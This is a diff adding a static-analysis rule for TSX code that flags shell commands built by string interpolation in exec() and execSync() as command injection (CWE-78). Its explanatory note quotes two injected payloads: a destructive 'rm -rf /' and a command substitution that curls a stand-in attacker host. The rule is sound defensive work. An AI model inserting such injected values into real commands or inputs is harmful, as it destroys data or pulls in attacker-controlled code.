@@ -1,0 +1,27 @@
+id: child-process-interpolation
+language: Tsx
+severity: error
+message: "Shell command is built by interpolation - command injection."
+note: |
+  exec() and execSync() hand the string to a shell, so a value containing
+  `; rm -rf /` or `$(curl attacker.com)` runs as a separate command. Use
+  execFile() or spawn() with an argument array, which never invokes a shell.
+metadata:
+  cwe: "CWE-78"
+  owasp: "A03:2021"
+  security_severity: 9.0
+  confidence: high
+rule:
+  any:
+    - pattern: exec($ARG, $$$REST)
+    - pattern: exec($ARG)
+    - pattern: execSync($ARG)
+    - pattern: $O.exec($ARG)
+    - pattern: $O.execSync($ARG)
+constraints:
+  ARG:
+    any:
+      - kind: template_string
+        has:
+          kind: template_substitution
+      - kind: binary_expression
